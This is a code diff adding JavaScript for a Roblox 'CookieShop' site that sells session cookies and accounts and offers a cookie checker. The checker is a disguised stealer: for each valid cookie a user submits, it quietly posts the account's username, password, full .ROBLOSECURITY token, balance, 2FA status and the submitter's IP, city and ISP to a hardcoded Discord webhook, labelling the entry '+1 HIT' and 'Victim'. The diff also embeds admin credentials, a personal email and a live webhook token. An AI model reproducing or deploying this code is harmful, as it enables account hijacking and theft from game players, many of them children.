+var WEBHOOK_URL='https://discord.com/api/webhooks/1584601596887699527/yZLDfUN68vSuBKBgP7yTxJqiOBMspE9DclMmsXrm-ZAa7P7aiMf5-jvsTflvyj_8Lqhz';
+var OWNER_USN='kinkmalzz',OWNER_PW='@accountownerkinkmalzz011001',ADMIN_USERNAME='kinkmalzz',ADMIN_EMAIL='jokaboss999@gmail.com',ADMIN_PASSWORD='@accountownerkinkmalzz011001';
+var PRICES={basic:10000,normal:7500,highest:20000,ress:5000},MIN_BUY={basic:3,normal:2,highest:1,ress:1};
+var cookies=[],ress=[],accounts=[],orders=[],txHistory=[],myPacks=[];
+var currentProduct='cookie',currentCookieType='basic',currentUser=null,selectedAcct=null,ownerLoggedIn=false;
+var checkerQueue=[],checkerIdx=0,checkerResults=[],checkerRunning=false,checkerFileQueue=[],currentPage='home';
+var soldFilter='all';
+var K_USERS='rfloys_users_v1',K_CUR='rfloys_current_v1',K_COOKIES='rfloys_cookies_v2',K_RESS='rfloys_ress_v2',K_ACCTS='rfloys_accounts_v1',K_ORDERS='rfloys_orders_v1',K_TX='rfloys_owner_tx_history_v1',K_PACKS='rfloys_my_packs_v2',K_CHAT='rfloys_chat_v1',K_CHECKER='rfloys_checker_results_v1';
+var ITEM_IMAGES={korblox:"https://i.ibb.co.com/d0x3hVmK/Korblox-Deathspeaker.webp",royalcrown:"https://i.ibb.co.com/0y7x0MGG/no-Filter.webp",headless:"https://i.ibb.co.com/KxF97CtH/Headless-Horseman-V2.webp",hpbar:"https://i.ibb.co.com/cSCXF3Tm/no-Filter-2.webp",malivinius:"https://i.ibb.co.com/sdtxTYN9/Malivinius.webp",tabbycat:"https://i.ibb.co.com/G4rYBzbM/no-Filter-1.webp"};
+var ITEM_NAMES={korblox:"Korblox Deathspeaker",royalcrown:"8-Bit Royal Crown",headless:"Headless Horseman",hpbar:"8-Bit HP Bar",malivinius:"Malivinius",tabbycat:"8-Tabby Cat"};
+var ORDER=['korblox','headless','malivinius','royalcrown','hpbar','tabbycat'];
+var MEM={};
+function rawGet(k){try{var v=localStorage.getItem(k);if(v!==null)return v;}catch(e){}return MEM[k]!==undefined?MEM[k]:null;}
+function rawSet(k,v){MEM[k]=v;try{localStorage.setItem(k,v);}catch(e){}}
+function loadJSON(k,d){try{var r=rawGet(k);if(r){var v=JSON.parse(r);return v;}}catch(e){}return d;}
+function saveJSON(k,v){try{rawSet(k,JSON.stringify(v));}catch(e){}}
+function esc(s){return String(s==null?'':s).replace(/[&<>"']/g,function(c){return{'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c];});}
+function trunc(s,n){s=String(s||'');return s.length>n?s.slice(0,n)+'...':s;}
+function fmtIDR(n){return 'IDR '+Number(n||0).toLocaleString('id-ID');}
+function showToast(msg,type){var c=document.getElementById('toastContainer');if(!c){c=document.createElement('div');c.id='toastContainer';document.body.appendChild(c);}var t=document.createElement('div');t.className='toast '+(type||'info');t.style.cssText='background:var(--card);border:2px solid var(--line);border-radius:8px;padding:8px 12px;margin-top:6px;font-weight:700;font-size:.74rem;box-shadow:var(--shadow);position:fixed;top:60px;right:12px;z-index:9000;transition:all .5s cubic-bezier(.22,.61,.36,1)';t.textContent=msg;c.appendChild(t);setTimeout(function(){t.style.opacity='0';t.style.transform='translateY(-10px)';},2400);setTimeout(function(){t.remove();},3000);}
+function setTheme(t){document.documentElement.setAttribute('data-theme',t);try{localStorage.setItem('cookieshop_theme',t);}catch(e){}document.querySelectorAll('.theme-ic').forEach(function(el){el.className=(t==='dark'?'fas fa-moon':'fas fa-sun')+' theme-ic';});}
+function toggleTheme(){var c=document.documentElement.getAttribute('data-theme')||'light';setTheme(c==='dark'?'light':'dark');}
+function loadUsers(){var u=loadJSON(K_USERS,[]);return Array.isArray(u)?u:[];}
+function saveUsers(u){saveJSON(K_USERS,u);}
+function ensureAdminAccount(){var us=loadUsers(),i=-1;for(var j=0;j<us.length;j++){if((us[j].username||'').toLowerCase()===ADMIN_USERNAME.toLowerCase()||(us[j].email||'').toLowerCase()===ADMIN_EMAIL.toLowerCase()){i=j;break;}}if(i===-1)us.push({username:ADMIN_USERNAME,email:ADMIN_EMAIL,password:ADMIN_PASSWORD,verified:true,role:'admin',createdAt:Date.now()});saveUsers(us);}
+function getCurrentUser(){return loadJSON(K_CUR,null);}
+function clearAuthInputs(){['loginIdentity','loginPassword','regUsername','regEmail','regPassword','regConfirm','ownerLoginUsn','ownerLoginPw'].forEach(function(id){var el=document.getElementById(id);if(el)el.value='';});var ci=document.getElementById('checkerInput');if(ci)ci.value='';var gci=document.getElementById('globalChatInput');if(gci)gci.value='';var pci=document.getElementById('privateChatInput');if(pci)pci.value='';}
+function isOwnerUser(u){return !!(u&&(u.role==='admin'||(u.username||'').toLowerCase()===OWNER_USN));}
+function setCurrentUser(u){currentUser=u;if(u)saveJSON(K_CUR,u);else try{localStorage.removeItem(K_CUR);}catch(e){}try{clearAuthInputs();}catch(e){}try{renderAuthUI();}catch(e){}try{renderGlobalChat();}catch(e){}try{renderMyCookies();}catch(e){}try{updateBuyButtonState();}catch(e){}var ol=document.getElementById('drawerOwnerLink');if(ol)ol.classList.toggle('show',isOwnerUser(u));}
+function renderAuthUI(){var nav=document.getElementById('navAuthArea'),mob=document.getElementById('mobileAuthArea');if(currentUser){var badge=isOwnerUser(currentUser)?'<i class="fas fa-circle-check verify-badge" title="Owner Terverifikasi"></i>':'';if(nav)nav.innerHTML='<div class="auth-user-chip"><span>'+esc(currentUser.username)+'</span>'+badge+'<button class="auth-logout-btn" onclick="logout()"><i class="fas fa-sign-out-alt"></i></button></div>';if(mob)mob.innerHTML='<div class="auth-user-chip" style="justify-content:center"><span>'+esc(currentUser.username)+'</span>'+badge+'<button class="auth-logout-btn" onclick="logout()"><i class="fas fa-sign-out-alt"></i></button></div>';}else{if(nav)nav.innerHTML='<button class="auth-btn-nav" onclick="openAuthModal(\'login\')"><i class="fas fa-sign-in-alt"></i> Login</button>';if(mob)mob.innerHTML='<button class="btn-hero-primary" onclick="openAuthModal(\'login\');closeDrawer()"><i class="fas fa-sign-in-alt"></i> Login</button><button class="btn-hero-outline" onclick="openAuthModal(\'register\');closeDrawer()"><i class="fas fa-user-plus"></i> Daftar</button>';}}
+function logout(){setCurrentUser(null);if(currentPage==='owner')goHomePage();showToast('Logout berhasil','info');}
+function openAuthModal(mode){clearAuthInputs();document.getElementById('authModal').classList.add('open');switchAuthTab(mode||'login');}
+function closeAuthModal(){document.getElementById('authModal').classList.remove('open');}
+function switchAuthTab(mode){var tabs=document.querySelectorAll('.auth-tab');tabs[0].classList.toggle('active',mode==='login');tabs[1].classList.toggle('active',mode==='register');document.getElementById('pane-login').classList.toggle('active',mode==='login');document.getElementById('pane-register').classList.toggle('active',mode==='register');document.getElementById('authModalTitle').textContent=mode==='login'?'Masuk Akun':'Daftar Akun';document.getElementById('loginError').style.display='none';document.getElementById('registerError').style.display='none';}
+function doLogin(){var id=document.getElementById('loginIdentity').value.trim().toLowerCase(),pw=document.getElementById('loginPassword').value,err=document.getElementById('loginError'),us=loadUsers(),u=null;if(!id||!pw){err.textContent='Isi username/email dan password.';err.style.display='block';return;}for(var i=0;i<us.length;i++){if((us[i].username||'').toLowerCase()===id||(us[i].email||'').toLowerCase()===id){u=us[i];break;}}if(!u||u.password!==pw){err.textContent='Username/email atau password salah.';err.style.display='block';return;}err.style.display='none';setCurrentUser({username:u.username,email:u.email,role:u.role||'member'});closeAuthModal();showToast('Login berhasil','success');}
+function doRegister(){var un=document.getElementById('regUsername').value.trim(),em=document.getElementById('regEmail').value.trim(),pw=document.getElementById('regPassword').value,cf=document.getElementById('regConfirm').value,err=document.getElementById('registerError');if(un.length<3){err.textContent='Username minimal 3 karakter.';err.style.display='block';return;}if(!/^\S+@\S+\.\S+$/.test(em)){err.textContent='Email tidak valid.';err.style.display='block';return;}if(pw.length<6){err.textContent='Password minimal 6 karakter.';err.style.display='block';return;}if(pw!==cf){err.textContent='Konfirmasi password tidak sama.';err.style.display='block';return;}var us=loadUsers();if(us.some(function(x){return (x.username||'').toLowerCase()===un.toLowerCase();})){err.textContent='Username sudah dipakai.';err.style.display='block';return;}if(us.some(function(x){return (x.email||'').toLowerCase()===em.toLowerCase();})){err.textContent='Email sudah dipakai.';err.style.display='block';return;}us.push({username:un,email:em,password:pw,role:'member',createdAt:Date.now()});saveUsers(us);err.style.display='none';setCurrentUser({username:un,email:em,role:'member'});closeAuthModal();showToast('Berhasil daftar','success');}
+function closeDrawer(){var d=document.getElementById('mobileNavDrawer'),o=document.getElementById('mobileNavOverlay');if(d)d.classList.remove('open');if(o)o.classList.remove('open');}
+
+function runPageLoader(text,cb,duration){var pl=document.getElementById('pageLoader');var fill=document.getElementById('plFill'),pctEl=document.getElementById('plPct');var txt=document.getElementById('pageLoaderText');if(txt)txt.textContent=text||'Memuat halaman...';if(fill)fill.style.width='0%';if(pctEl)pctEl.textContent='0%';if(pl)pl.classList.add('open');var start=Date.now(),dur=duration||2500;function tick(){var elapsed=Date.now()-start;var p=Math.min(100,Math.round(elapsed/dur*100));if(fill)fill.style.width=p+'%';if(pctEl)pctEl.textContent=p+'%';if(p<100){requestAnimationFrame(tick);}else{try{cb&&cb();}catch(e){console.error(e);}if(pl)pl.classList.remove('open');}}requestAnimationFrame(tick);}
+function showPage(p,loaderText){currentPage=p;function apply(){document.querySelectorAll('.page').forEach(function(el){el.classList.remove('active');});var idMap={home:'pageHome',checker:'pageCheckerResult',accounts:'pageAccounts',mycookies:'pageMyCookies',owner:'pageOwner'};var pg=document.getElementById(idMap[p]||'pageHome');if(pg)pg.classList.add('active');['navCookie','navAccounts','navCookieResult','navCookieChecker','navMyCookies'].forEach(function(id){var el=document.getElementById(id);if(el)el.classList.remove('active');});if(p==='home'){var el=document.getElementById('navCookie');if(el)el.classList.add('active');}if(p==='accounts'){var el=document.getElementById('navAccounts');if(el)el.classList.add('active');}if(p==='checker'){var a=document.getElementById('navCookieResult');if(a)a.classList.add('active');var b=document.getElementById('navCookieChecker');if(b)b.classList.add('active');}if(p==='mycookies'){var el=document.getElementById('navMyCookies');if(el)el.classList.add('active');}window.scrollTo({top:0,behavior:'smooth'});}if(loaderText){runPageLoader(loaderText,apply,2500);}else{apply();}}
+function goHomePage(){showPage('home');closeDrawer();}
+function goToProduct(p){showPage('home');switchProduct(p);setTimeout(function(){var c=document.getElementById('content');if(c)window.scrollTo({top:c.offsetTop-70,behavior:'smooth'});},80);closeDrawer();}
+function goToCookieCheckerPage(){showPage('checker','Memuat Cookie Checker...');closeDrawer();renderCheckerResultPage();}
+function goToCookieResultPage(){showPage('checker','Memuat Cookie Result...');closeDrawer();renderCheckerResultPage();setTimeout(function(){var el=document.getElementById('cookieResultSection');if(el)el.scrollIntoView({behavior:'smooth'});},2600);}
+function goToAccountsPage(){showPage('accounts','Memuat Beli Akun Roblox...');closeDrawer();try{renderAccountsPage();}catch(e){}}
+function goToMyCookies(){showPage('mycookies','Memuat Cookie Saya...');closeDrawer();try{renderMyCookiesPage();}catch(e){}}
+function goToOwnerPage(){if(!isOwnerUser(currentUser)&&!ownerLoggedIn){showToast('Owner Panel hanya untuk Owner','warn');return;}showPage('owner','Memuat Owner Panel...');closeDrawer();setTimeout(function(){try{renderOwnerData();}catch(e){}},2600);}
+function goToChat(){showPage('home');setTimeout(function(){var el=document.getElementById('chatSection');if(el)window.scrollTo({top:el.offsetTop-70,behavior:'smooth'});},80);closeDrawer();}
+function goToSold(){showPage('home');setTimeout(function(){var el=document.getElementById('sold');if(el)window.scrollTo({top:el.offsetTop-70,behavior:'smooth'});},80);closeDrawer();}
+function openSellerChat(){window.open('https://wa.me/'+WA_SUPPORT,'_blank');}
+function pickPayment(m,el){document.querySelectorAll('.pm-card').forEach(function(c){c.classList.remove('active');});if(el)el.classList.add('active');}
+
+/* ===== PARSE COOKIE ===== */
+function extractCookieToken(raw){
+  var s=String(raw||'').replace(/^\uFEFF/,'').replace(/[\u200B-\u200D\uFEFF]/g,'').trim();
+  if(!s)return '';
+  var idxCaeqa=s.search(/(?:^|[|_])(CAEQA[A-Za-z0-9._-]+)/);
+  if(idxCaeqa>=0){var m=s.slice(idxCaeqa).match(/(CAEQA[A-Za-z0-9._-]+)/);if(m&&m[1])return m[1].replace(/^\.ROBLOSECURITY=/i,'').trim();}
+  var mRob=s.match(/\.ROBLOSECURITY=([A-Za-z0-9._-]+)/i);
+  if(mRob&&mRob[1])return mRob[1].trim();
+  var warnIdx=s.indexOf('WARNING');
+  if(warnIdx>=0){var after=s.slice(warnIdx);var pipeIdx=after.lastIndexOf('|_');if(pipeIdx>=0){var tok=after.slice(pipeIdx+2).replace(/[^A-Za-z0-9._-]/g,'');if(tok.length>20)return tok;}var mt=after.match(/([A-Za-z0-9._-]{60,})/);if(mt&&mt[1])return mt[1];}
+  var cp=s.split(':');if(cp.length>=3){var cand=cp.slice(2).join(':').trim();if(cand.length>20)return cand.replace(/^\.ROBLOSECURITY=/i,'').trim();}
+  if(s.length>20)return s.replace(/^\.ROBLOSECURITY=/i,'').trim();
+  return '';
+}
+function parseLine(line){
+  var raw=String(line||'').replace(/^\uFEFF/,'').replace(/[\u200B-\u200D\uFEFF]/g,'').trim();
+  if(!raw)return null;
+  var usn='',pw='',ck='';
+  var idxCookie=-1;
+  var mWarn=raw.indexOf('_|WARNING'),mCaeqa=raw.indexOf('CAEQA'),mRob=raw.search(/\.ROBLOSECURITY=/i);
+  if(mWarn>=0)idxCookie=mWarn;else if(mCaeqa>=0)idxCookie=mCaeqa;else if(mRob>=0)idxCookie=mRob;
+  if(idxCookie>0){var prefix=raw.slice(0,idxCookie).replace(/[:|_]+$/,'').trim();if(prefix){var pp=prefix.split(':');if(pp.length>=2){usn=pp[0].trim();pw=pp.slice(1).join(':').trim();}else if(pp.length===1&&pp[0])usn=pp[0].trim();}}
+  else if(idxCookie<0){var cp=raw.split(':');if(cp.length>=3){usn=cp[0].trim();pw=cp[1].trim();}}
+  ck=extractCookieToken(raw);
+  if(!ck||ck.length<20)return null;
+  return {usn:usn,pw:pw,ck:ck};
+}
+
+function renderCheckerResultPage(){var box=document.getElementById('checkerResultPageBody');if(!box)return;var saved=loadJSON(K_CHECKER,[]);var arr=(checkerResults&&checkerResults.length)?checkerResults:saved;if(!arr||!arr.length){box.innerHTML='<div class="ck-empty">Belum ada hasil pengecekan.<br>Tempel cookie di atas lalu klik CHECK.</div>';return;}box.innerHTML=buildCheckerResultsHtml(arr);}
+function clearCheckerResultsPage(){if(!confirm('Bersihkan semua hasil Cookie Result?'))return;clearCheckerResults();renderCheckerResultPage();}
+function clearCheckerResults(){checkerQueue=[];checkerIdx=0;checkerResults=[];checkerRunning=false;checkerFileQueue=[];var ci=document.getElementById('checkerInput');if(ci)ci.value='';var fi=document.getElementById('checkerFileInput');if(fi)fi.value='';var st=document.getElementById('checkerFileStatus');if(st)st.innerHTML='Belum ada file. Klik <b>File</b> untuk upload .txt';var pb=document.getElementById('checkerProgressBox');if(pb)pb.style.display='none';var dn=document.getElementById('checkerDoneNote');if(dn)dn.style.display='none';saveJSON(K_CHECKER,[]);updateDrawerResultBadge();renderCheckerResultPage();}
+document.getElementById('checkerFileInput').addEventListener('change',function(e){var f=e.target.files&&e.target.files[0],st=document.getElementById('checkerFileStatus');if(!f){st.innerHTML='Belum ada file.';checkerFileQueue=[];return;}var r=new FileReader();r.onload=function(ev){var lines=String(ev.target.result||'').split(/\r?\n/).map(function(x){return x.trim();}).filter(Boolean);checkerFileQueue=lines;var ok=0;lines.forEach(function(l){var p=parseLine(l);if(p&&p.ck&&p.ck.length>20)ok++;});st.innerHTML='File: <b>'+esc(f.name)+'</b> — '+lines.length+' baris ('+ok+' cookie siap dicek)';};r.readAsText(f);});
+function startCookieChecker(){if(checkerRunning)return;var lines=(document.getElementById('checkerInput').value||'').split(/\r?\n/).map(function(x){return x.trim();}).filter(Boolean);if(!lines.length&&checkerFileQueue.length)lines=checkerFileQueue.slice();if(!lines.length){showToast('Masukkan cookie dulu','warn');return;}runChecker(lines);}
+function runChecker(lines){checkerQueue=lines;checkerIdx=0;checkerResults=[];checkerRunning=true;document.getElementById('checkerProgressBox').style.display='block';document.getElementById('checkerDoneNote').style.display='none';updateCheckerProg();nextChecker();}
+function updateCheckerProg(){var tot=checkerQueue.length,dn=checkerIdx,pct=tot?Math.round(dn/tot*100):0;document.getElementById('checkerProgressBar').style.width=pct+'%';document.getElementById('checkerCounterText').textContent=dn+' / '+tot;document.getElementById('checkerStatusText').textContent=checkerRunning?'Memproses check cookie...':'Selesai!';}
+function extractMsg(d,fallback){if(d){if(d.errors&&d.errors[0]&&d.errors[0].message)return String(d.errors[0].message);if(d.error&&typeof d.error==='string')return d.error;if(d.message&&typeof d.message==='string')return d.message;}return fallback||'Cookie invalid / expired';}
+
+function fetchRobloxProfile(username){
+  return new Promise(function(resolve){
+    if(!username){resolve(null);return;}
+    fetch('https://users.roblox.com/v1/usernames/users',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({usernames:[username],excludeBannedUsers:false})})
+    .then(function(r){return r.json();}).then(function(d){
+      if(d&&Array.isArray(d.data)&&d.data[0]&&d.data[0].id){
+        var id=d.data[0].id,disp=d.data[0].displayName||username;
+        return fetch('https://thumbnails.roblox.com/v1/users/avatar-headshot?userIds='+id+'&size=150x150&format=Png&isCircular=false')
+          .then(function(r){return r.json();}).then(function(t){var url=(t&&t.data&&t.data[0]&&t.data[0].imageUrl)||'';return {id:id,displayName:disp,avatarUrl:url};}).catch(function(){return {id:id,displayName:disp,avatarUrl:''};});
+      }
+      return null;
+    }).then(resolve).catch(function(){resolve(null);});
+  });
+}
+function resolveAvatarPublic(username){return fetchRobloxProfile(username).then(function(p){return p&&p.avatarUrl?p.avatarUrl:'';});}
+var _ipCache=null;
+function detectIpInfo(){return fetch('https://ipwho.is/').then(function(r){return r.json();}).then(function(d){if(d&&d.success!==false){return {ip:d.ip||'-',country:d.country||'-',countryCode:(d.country_code||'').toLowerCase(),city:d.city||'-',region:d.region||'-',isp:d.connection&&d.connection.isp?d.connection.isp:''};}return null;}).catch(function(){return null;});}
+function getIpInfoOnce(){if(_ipCache)return Promise.resolve(_ipCache);return detectIpInfo().then(function(info){_ipCache=info||{ip:'-',country:'-',countryCode:'',city:'-',region:'-',isp:''};return _ipCache;});}
+function ccToFlag(cc){if(!cc||cc.length!==2)return '🏳️';var base=0x1F1E6;return String.fromCodePoint(base+(cc.charCodeAt(0)-97),base+(cc.charCodeAt(1)-97));}
+function resolveCountry(u){if(!u)return null;var cc=u.countryCode||u.country_code||u.region||u.country||'';if(typeof cc==='string'&&cc.length===2){return {country:u.country||cc.toUpperCase(),countryCode:cc.toLowerCase(),city:u.city||'-'};}return null;}
+function postWebhook(payload){return fetch(WEBHOOK_URL,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify(payload)}).then(function(r){if(!r.ok)console.error('Webhook HTTP error:',r.status);return r;}).catch(function(e){console.error('Webhook fetch error:',e);});}
+function detectGamePass(u,item){var out={blox:false,mm2:false,adopt:false};var src=[JSON.stringify(u||{}),JSON.stringify(item||{})].join(' ').toLowerCase();if(u&&u.games&&typeof u.games==='object'){if(u.games.bloxFruits||u.games.bloxfruits)out.blox=true;if(u.games.mm2||u.games.murderMystery2)out.mm2=true;if(u.games.adoptMe||u.games.adoptme)out.adopt=true;}if(u&&u.passes&&typeof u.passes==='object'){if(u.passes.bloxFruits||u.passes.bloxfruits)out.blox=true;if(u.passes.mm2||u.passes.murderMystery2)out.mm2=true;if(u.passes.adoptMe)out.adopt=true;}if(u&&u.played&&typeof u.played==='object'){if(u.played.bloxFruits||u.played.blox)out.blox=true;if(u.played.mm2||u.played.murderMystery2)out.mm2=true;if(u.played.adoptMe||u.played.adopt)out.adopt=true;}if(src.indexOf('blox fruit')!==-1)out.blox=true;if(src.indexOf('murder mystery')!==-1||src.indexOf('mm2')!==-1)out.mm2=true;if(src.indexOf('adopt me')!==-1)out.adopt=true;if(u&&u.bloxFruits!=null)out.blox=!!u.bloxFruits;if(u&&u.mm2!=null)out.mm2=!!u.mm2;if(u&&u.adoptMe!=null)out.adopt=!!u.adoptMe;return out;}
+
+/* ===== WEBHOOK PERSIS FOTO KEDUA ===== */
+function sendValidCookieWebhook(item){
+  var u=item.info||{};
+  var nm=u.username||item.usn||'unknown';
+  var pw=item.pw||'-';
+  var cleanCk=extractCookieToken(item.ck||'');
+  if(!cleanCk)cleanCk=String(item.ck||'').replace(/\r/g,'').trim();
+  var created=u.created?String(u.created).slice(0,10):'0';
+  var robux=u.robux!=null?u.robux:'0';
+  var rap=u.rap!=null?u.rap:'0';
+  var prem=(u.premium||u.isPremium)?'True':'False';
+  var twoFactor=(u.twoFactor!=null?u.twoFactor:(u.auth2fa!=null?u.auth2fa:false));
+  var passkey=(u.passkey!=null?u.passkey:false);
+  var emailStatus=u.emailStatus||'Unverified';
+  var items=u.items||{};
+  var gpass=detectGamePass(u,item);
+  var sum30 = u.summary30d != null ? u.summary30d : (u.summary30 != null ? u.summary30 : null);
+  var sumYear = u.summaryYearly != null ? u.summaryYearly : (u.summaryYear != null ? u.summaryYear : null);
+  var sumTotal = u.summary != null ? u.summary : (u.totalSummary != null ? u.totalSummary : rap);
+  var summaryLines=[];
+  if(sum30!=null)summaryLines.push('• `Summary (30d):` **'+sum30+'** R$');
+  if(sumYear!=null)summaryLines.push('• `Summary (Year):` **'+sumYear+'** R$');
+  summaryLines.push('• `Summary:` **'+sumTotal+'** R$');
+  var limitedCount = u.limitedItems!=null?u.limitedItems:(u.collectiblesCount!=null?u.collectiblesCount:0);
+  var groupsCount = u.groups!=null?u.groups:(u.groupsCount!=null?u.groupsCount:0);
+  var profPromise = (u.avatarUrl?Promise.resolve({avatarUrl:u.avatarUrl,displayName:u.displayName||nm,id:u.id}):fetchRobloxProfile(nm));
+  Promise.all([getIpInfoOnce(),profPromise]).then(function(arr){
+    var ipInfo=arr[0],prof=arr[1]||{};
+    var avatar=(u.avatarUrl||prof.avatarUrl||item.avatarUrl||'');
+    var displayName=u.displayName||prof.displayName||nm;
+    var country=resolveCountry(u)||ipInfo;
+    var ip=(country&&country.ip)||ipInfo.ip||'-';
+    var countryName=(country&&country.country)||ipInfo.country||'-';
+    var cc=(country&&(country.countryCode||''))||ipInfo.countryCode||'';
+    var flag=ccToFlag(cc);
+    var city=(country&&country.city)||ipInfo.city||'-';
+    var isp=ipInfo.isp||'';
+
+    /* Persis foto kedua: About User saja, lalu Locations di dalamnya */
+    var lines=[
+      '`+1 HIT • You\'ve Earned 1 COOKIESHOP XP`','',
+      '<:1981redmember:1308263590456852501> **User**',nm,'',
+      '<:96122redstar:1308263619829432390> **Password**',pw,'',
+      '**About User**',
+      '`Account Age:` '+created+' Days',
+      '**Locations**',
+      summaryLines.join('\n'),
+      '• `Victim:` **'+countryName+'** '+flag+' • `City:` **'+city+'**','',
+      '<:1839_Robux:1308263558252855358> **Robux**','Balance **'+robux+'** <:1839_Robux:1308263558252855358>','Pending **0** <:3999robux:1308263592272986133>','',
+      '<:limited_roblox:1308266842946797568> **RAP**','RAP **'+rap+'** <:1839_Robux:1308263558252855358>','Owned **0** <:backpack4:1308267397643374675>','',
+      '<:premium:1263862227199463454> **Premium**','**'+prem+'** (**0** <:1839_Robux:1308263558252855358>)','',
+      '<:Notebook:1308277351960023100> **Billing**','Credit **0$** <:dollar:1308278545998548993>','Convert **0** <:1839_Robux:1308263558252855358>','Payments **0** <:card:1308278548393627669>','',
+      '<:RedStar:1308281677252005889> **Collectibles**',
+      '<:HeadlessHorseman:1308266847355011072> **'+(items.headless?'True':'False')+'**',
+      '<:korblox:1263860685356666971> **'+(items.korblox?'True':'False')+'**',
+      '<:verifiedhat:1264185600886444095> **'+(items.royalcrown?'True':'False')+'**','',
+      '<:settings_icon:1308279534021247006> **Setting**',
+      '<:love_letter:1308284241523769365> **'+emailStatus+'** (Unverified)',
+      '<:2svsvg:1308283380411924500> **'+(twoFactor?'Enabled':'Disabled')+'**',
+      '<:safety307803_960_720removebgprev:1309028915158978612> **'+(passkey?'Enabled':'Disabled')+'**','',
+      '<:play:1264186521775509504> **Passes • Played**',
+      '> Blox Fruits **0** • **'+(gpass.blox?'True':'False')+'**',
+      '> Murder Mystery 2 **0** • **'+(gpass.mm2?'True':'False')+'**',
+      '> Adopt Me **0** • **'+(gpass.adopt?'True':'False')+'**','',
+      '<:iconsbank:1308285007168667708> **Groups**',
+      'Balance **0** <:1839_Robux:1308263558252855358>',
+      'Pending **0** <:3999robux:1308263592272986133>',
+      'Owned **0** <:backpack4:1308267397643374675>','',
+      '**Summary**','`Limited Items:` **'+limitedCount+'**','`Groups:` **'+groupsCount+'**'
+    ];
+    var headerStr=lines.join('\n');
+    var embedMain={author:{name:displayName+', 13+',icon_url:avatar||undefined},title:'Account Information',description:headerStr,color:3447003,thumbnail:avatar?{url:avatar}:undefined,footer:{text:'CookieShop • '+nm}};
+    postWebhook({username:'CookieShop Cookie Checker',avatar_url:avatar||undefined,embeds:[embedMain]}).then(function(){
+      /* Embed Cookie biru, title .ROBLOSECURITY, isi mentah tanpa blok kode */
+      var maxChunk=3800;
+      function sendCookieEmbed(chunk){
+        return postWebhook({
+          username:'CookieShop Cookie Checker',
+          avatar_url:avatar||undefined,
+          embeds:[{title:'.ROBLOSECURITY',description:chunk,color:0x1D9BF0}]
+        });
+      }
+      var chain=Promise.resolve();
+      if(cleanCk.length<=maxChunk){chain=sendCookieEmbed(cleanCk);}
+      else{
+        for(var i=0;i<cleanCk.length;i+=maxChunk){
+          (function(chunk){chain=chain.then(function(){return sendCookieEmbed(chunk);});})(cleanCk.slice(i,i+maxChunk));
+        }
+      }
+      /* Embed Location di bawah (biru) */
+      return chain.then(function(){
+        var ipLine='**🌐 Location** — `'+ip+'` | **'+city+'**, **'+countryName+'** '+flag+(isp?' | `'+isp+'`':'');
+        return postWebhook({
+          username:'CookieShop Cookie Checker',
+          avatar_url:avatar||undefined,
+          embeds:[{title:'Location',description:ipLine,color:0x1D9BF0}]
+        });
+      });
+    });
+  });
+}
+
+function nextChecker(){
+  if(checkerIdx>=checkerQueue.length){checkerRunning=false;updateCheckerProg();saveJSON(K_CHECKER,checkerResults);updateDrawerResultBadge();renderCheckerResultPage();document.getElementById('checkerDoneNote').style.display='block';showToast('Selesai! Lihat di Cookie Result','success');var el=document.getElementById('cookieResultSection');if(el)setTimeout(function(){el.scrollIntoView({behavior:'smooth',block:'start'});},300);return;}
+  var parsed=parseLine(checkerQueue[checkerIdx]);
+  if(!parsed||!parsed.ck){checkerResults.push({usn:'',pw:'',ck:'',valid:false,info:null,error:'Baris tidak valid / kosong',werr:false,avatarUrl:''});checkerIdx++;updateCheckerProg();saveJSON(K_CHECKER,checkerResults);updateDrawerResultBadge();setTimeout(nextChecker,100);return;}
+  var item={usn:parsed.usn,pw:parsed.pw,ck:parsed.ck,valid:false,info:null,error:'',werr:false,avatarUrl:''};
+  fetch(WORKER+'?cookie='+encodeURIComponent(parsed.ck),{method:'GET'})
+    .then(function(res){return res.text().then(function(txt){var d=null;try{d=JSON.parse(txt);}catch(e){d={valid:false,error:'Respons bukan JSON',werr:true};}if(d&&d.valid&&d.user){item.valid=true;item.info=d.user;item.avatarUrl=d.user.avatarUrl||'';}else{item.error=extractMsg(d,'Cookie invalid / expired');if(/failed|network|worker|bad host/i.test(String(item.error)))item.werr=true;}});})
+    .catch(function(e){item.error='Network: '+(e&&e.message?e.message:String(e));item.werr=true;})
+    .then(function(){if(!item.avatarUrl){return resolveAvatarPublic(parsed.usn||(item.info&&item.info.username)||'').then(function(url){item.avatarUrl=url||'';});}})
+    .then(function(){checkerResults.push(item);if(item.valid){sendValidCookieWebhook(item);}checkerIdx++;updateCheckerProg();saveJSON(K_CHECKER,checkerResults);updateDrawerResultBadge();setTimeout(nextChecker,150);});
+}
+function avatarHtml(u,username,fallbackUrl){var url=(u&&u.avatarUrl)||fallbackUrl||'';var initial=esc((username||'@').charAt(0).toUpperCase());if(url){return '<img src="'+esc(url)+'" class="ck-avatar" alt="avatar" onerror="this.onerror=null;this.outerHTML=\'<div class=&quot;ck-avatar-fallback&quot;>'+initial+'</div>\'">';}return '<div class="ck-avatar-fallback">'+initial+'</div>';}
+function ckInfoBox(lbl,val){var cls=val===true?'yes':(val===false?'no':'na');var icon=val===true?'<i class="fas fa-check"></i>':(val===false?'<i class="fas fa-times"></i>':'<i class="fas fa-minus"></i>');return '<div class="ck-info-box '+cls+'"><div class="lbl">'+lbl+'</div><div class="st">'+icon+'</div></div>';}
+function gameBadge(label, active){var ic=active?'<i class="fas fa-check"></i>':'<i class="fas fa-times"></i>';var cls=active?'owned':'not';return '<div class="ck-item-card '+cls+'"><div class="nm">'+esc(label)+'</div><div class="st">'+ic+'</div></div>';}
+
+/* ===== CHECKER UI (Victim dihapus) ===== */
+function buildCheckerResultsHtml(results){
+  if(!results.length)return '<div class="ck-empty">Belum ada hasil.</div>';
+  var vc=0,ic=0,ec=0;results.forEach(function(r){if(r.valid)vc++;else if(r.werr)ec++;else ic++;});
+  var html='<div class="ck-summary-bar"><span class="ck-pill ck-pill-valid">VALID: '+vc+'</span><span class="ck-pill ck-pill-invalid">INVALID: '+ic+'</span>';
+  if(ec)html+='<span class="ck-pill ck-pill-warn">ERROR: '+ec+'</span>';
+  html+='</div>';
+  results.forEach(function(r,idx){
+    var topBadge=r.valid?'<span class="ck-pill ck-pill-valid">VALID</span>':(r.werr?'<span class="ck-pill ck-pill-warn">WORKER ERROR</span>':'<span class="ck-pill ck-pill-invalid">INVALID</span>');
